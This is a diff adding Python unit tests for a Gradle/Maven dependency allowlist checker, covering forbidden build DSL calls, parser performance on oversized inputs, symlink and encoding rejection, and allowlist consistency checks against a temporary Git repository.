+            policy.maven_guarded("x/build.gradle.kts", boom, 1)
+
+    def test_implicit_artifact_dsl_is_forbidden(self) -> None:
+        for call in (
+            "useJUnitJupiter()",
+            'useJUnitJupiter("5.10.0")',
+            "useJUnit()",
+            "useKotlinTest()",
+            "useSpock()",
+            "useTestNG()",
+            "ktlint()",
+        ):
+            with self.subTest(call):
+                self.reject(
+                    {"build.gradle.kts": f"testing {{ {call} }}\n"}, "forbidden"
+                )
+        self.reject(
+            {"build.gradle.kts": 'x.kotlinCompilerExtensionVersion = "1"\n'},
+            "forbidden",
+        )
+
+    def test_tool_version_is_reviewed_only_inside_jacoco(self) -> None:
+        for good in (
+            'jacoco { toolVersion = "0.8.12" }\n',
+            'jacoco {\n    toolVersion = "0.8.14"\n    applyTo(x)\n}\n',
+        ):
+            self.assertEqual(self.inventory({"build.gradle.kts": good}), {})
+        for bad in (
+            'detekt { toolVersion = "1.0" }\n',
+            "jacoco { toolVersion = v }\n",
+            'jacoco { toolVersion = "${v}" }\n',
+            'jacoco { toolVersion = "bad version" }\n',
+            'toolVersion = "0.8.12"\n',
+            'jacoco { toolVersion = "0.8.12"; toolVersion = "1" }\n',
+        ):
+            with self.subTest(bad):
+                self.reject({"build.gradle.kts": bad}, "")
+
+    def test_kotlin_plugin_shorthand_and_builtin_ids(self) -> None:
+        names = self.names(
+            'plugins { kotlin("plugin.serialization") version "2.0.0" }\n'
+        )
+        self.assertIn("plugin:org.jetbrains.kotlin.plugin.serialization", names)
+        for body in ('id("java")', 'id("java-library")', "java", "`java-library`"):
+            with self.subTest(body):
+                self.assertEqual(self.names(f"plugins {{ {body} }}\n"), set())
+
+    def test_unexpected_files_under_the_scan_are_rejected(self) -> None:
+        self.reject({"x/build-logic/y.txt": ""}, "buildSrc/build-logic")
+
+    def test_empty_manifest_list_reads_nothing_from_git(self) -> None:
+        with tempfile.TemporaryDirectory() as directory:
+            root = Path(directory)
+            subprocess.run(["git", "init", "-q"], cwd=root, check=True)
+            (root / "unrelated.txt").write_text("x")
+            subprocess.run(["git", "add", "."], cwd=root, check=True)
+            self.assertEqual(policy.git_index_texts(root, []), {})
+
+
+class MavenPerformanceTests(unittest.TestCase):
+    def test_many_references_to_a_large_bundle_are_memoised(self) -> None:
+        members = "\n".join(f'm{i} = "o:m{i}:1"' for i in range(5000))
+        bundle = ", ".join(f'"m{i}"' for i in range(5000))
+        toml = f"[libraries]\n{members}\n[bundles]\nb = [{bundle}]\n"
+        script = "dependencies {\n" + "implementation(libs.bundles.b)\n" * 20000 + "}\n"
+        started = time.perf_counter()
+        catalog = policy.MavenCatalog(toml, "gradle/libs.versions.toml")
+        policy.MavenScript(script, "build.gradle.kts", catalog)
+        self.assertLess(time.perf_counter() - started, 1.0)
+
+    def timed(self, text: str) -> float:
+        started = time.perf_counter()
+        try:
+            policy.MavenScript(text, "build.gradle.kts", None)
+        except policy.PolicyError:
+            pass
+        return time.perf_counter() - started
+
+    def test_adversarial_inputs_finish_quickly(self) -> None:
+        cases = {
+            "50k comment lines": "// filler\n" * 50_000,
+            "50k plain lines": "val x = 1\n" * 50_000,
+            "spaces after apply": "apply" + " " * 100_000 + "x\n",
+            "deep nesting": "dependencies {" * 5_000 + "}" * 5_000,
+            "unterminated nesting": "(" * 200_000,
+            "many strings": 'val s = "a"\n' * 50_000,
+            "import chain": "import " * 20_000 + "\n",
+            "val colon chain": "val a:" * 20_000 + "\n",
+            "val chain": "val a = platform(a)\n" * 20_000,
+            "quoted calls": '"a" ' * 20_000,
+            "backticks": "`a` " * 20_000,
+            "30k dependencies": "dependencies {\n"
+            + 'implementation("a.b:c:1")\n' * 30_000
+            + "}\n",
+        }
+        for name, text in cases.items():
+            with self.subTest(name):
+                self.assertLess(self.timed(text), 2.0)
+
+    def test_deep_nesting_fails_closed(self) -> None:
+        with self.assertRaisesRegex(policy.PolicyError, "nesting deeper"):
+            policy.MavenScript("a(" * 100 + ")" * 100, "build.gradle.kts", None)
+        with self.assertRaisesRegex(policy.PolicyError, "nesting deeper"):
+            policy.MavenScript(
+                "dependencies { implementation("
+                + "platform(" * 400
+                + '"a:b"'
+                + ")" * 401
+                + "}",
+                "build.gradle.kts",
+                None,
+            )
+
+
+class MavenPolicyTests(unittest.TestCase):
+    """End-to-end ``check --ecosystem maven`` against a throwaway Git repo."""
+
+    BUILD = 'dependencies { testImplementation("org.example:lib:1") }\n'
+
+    def run_check(
+        self,
+        allowed: list[str],
+        build: str | None = None,
+        extra: Mapping[str, str] | None = None,
+        mutate=None,
+    ) -> tuple[int, str]:
+        with tempfile.TemporaryDirectory() as directory:
+            root = Path(directory)
+            subprocess.run(["git", "init", "-q"], cwd=root, check=True)
+            (root / "pkg").mkdir()
+            (root / "pkg" / "build.gradle.kts").write_text(
+                self.BUILD if build is None else build, encoding="utf-8"
+            )
+            for relative, text in (extra or {}).items():
+                (root / relative).parent.mkdir(parents=True, exist_ok=True)
+                (root / relative).write_text(text, encoding="utf-8")
+            allowlist = root / "maven-allowlist.json"
+            allowlist.write_text(
+                json.dumps(
+                    {
+                        "schema_version": 1,
+                        "ecosystem": "maven",
+                        "allowed_dependency_names": allowed,
+                    }
+                ),
+                encoding="utf-8",
+            )
+            subprocess.run(["git", "add", "."], cwd=root, check=True)
+            if mutate is not None:
+                mutate(root)
+            errors = io.StringIO()
+            output = io.StringIO()
+            with contextlib.redirect_stderr(errors), contextlib.redirect_stdout(output):
+                result = policy.main(
+                    [
+                        "check",
+                        "--ecosystem",
+                        "maven",
+                        "--root",
+                        str(root),
+                        "--allowlist",
+                        str(allowlist),
+                    ]
+                )
+            return result, errors.getvalue() + output.getvalue()
+
+    def test_exact_match_passes(self) -> None:
+        result, output = self.run_check(["org.example:lib"])
+        self.assertEqual(result, 0, output)
+
+    def test_unlisted_name_fails(self) -> None:
+        result, output = self.run_check([])
+        self.assertEqual(result, 1)
+        self.assertIn("New dependency names require explicit review", output)
+        self.assertIn("org.example:lib", output)
+
+    def test_stale_entry_fails(self) -> None:
+        result, output = self.run_check(["org.example:gone", "org.example:lib"])
+        self.assertEqual(result, 1)
+        self.assertIn("must be deleted from the allowlist", output)
+        self.assertIn("org.example:gone", output)
+
+    def test_unsorted_allowlist_fails(self) -> None:
+        result, output = self.run_check(["org.example:lib", "org.example:a"])
+        self.assertEqual(result, 1)
+        self.assertIn("sorted and unique", output)
+
+    def test_dynamic_coordinate_fails_the_command_with_file_and_line(self) -> None:
+        result, output = self.run_check(
+            ["org.example:lib"], build='dependencies {\n  api("g:" + n)\n}\n'
+        )
+        self.assertEqual(result, 1)
+        self.assertIn("pkg/build.gradle.kts:2:", output)
+
+    def test_content_comes_from_the_index_not_the_working_tree(self) -> None:
+        def dirty(root: Path) -> None:
+            (root / "pkg" / "build.gradle.kts").write_text(
+                'dependencies { api("org.evil:x:1") }\n', encoding="utf-8"
+            )
+
+        result, output = self.run_check(["org.example:lib"], mutate=dirty)
+        self.assertEqual(result, 0, output)
+
+    def test_symlinked_manifests_are_rejected(self) -> None:
+        def link(root: Path) -> None:
+            (root / "evil.gradle.kts").symlink_to("pkg/build.gradle.kts")
+            subprocess.run(["git", "add", "."], cwd=root, check=True)
+
+        result, output = self.run_check(["org.example:lib"], mutate=link)
+        self.assertEqual(result, 1)
+        self.assertIn("only regular files", output)
+
+    def test_non_utf8_manifest_is_rejected(self) -> None:
+        def binary(root: Path) -> None:
+            (root / "pkg" / "other.gradle.kts").write_bytes(b"\xff\xfe")
+            subprocess.run(["git", "add", "."], cwd=root, check=True)
+
+        result, output = self.run_check(["org.example:lib"], mutate=binary)
+        self.assertEqual(result, 1)
+        self.assertIn("not valid UTF-8", output)
+
+    def test_build_logic_and_groovy_files_fail_the_command(self) -> None:
+        for relative in ("buildSrc/Plugin.kt", "x/build.gradle", "src/y.gradle.kts"):
+            with self.subTest(relative):
+                result, output = self.run_check(
+                    ["org.example:lib"], extra={relative: ""}
+                )
+                self.assertEqual(result, 1)
+                self.assertIn(relative, output)
+
+    def test_the_real_repository_matches_its_allowlist(self) -> None:
+        errors = io.StringIO()
+        output = io.StringIO()
+        with contextlib.redirect_stderr(errors), contextlib.redirect_stdout(output):
+            result = policy.main(["check", "--ecosystem", "maven"])
+        self.assertEqual(result, 0, errors.getvalue())
+        self.assertIn("maven dependency inventory matches", output.getvalue())
+
+    def test_local_in_repository_coordinates_are_never_listed(self) -> None:
+        allowlist = policy.load_allowlist(
+            Path(policy.__file__).resolve().parents[2]
+            / policy.DEFAULT_ALLOWLISTS["maven"],
+            "maven",
+        )
+        self.assertFalse(
+            [name for name in allowlist if name.startswith("com.codingadventures:")]
+        )
 
 
 class DependencyPolicyTests(unittest.TestCase):
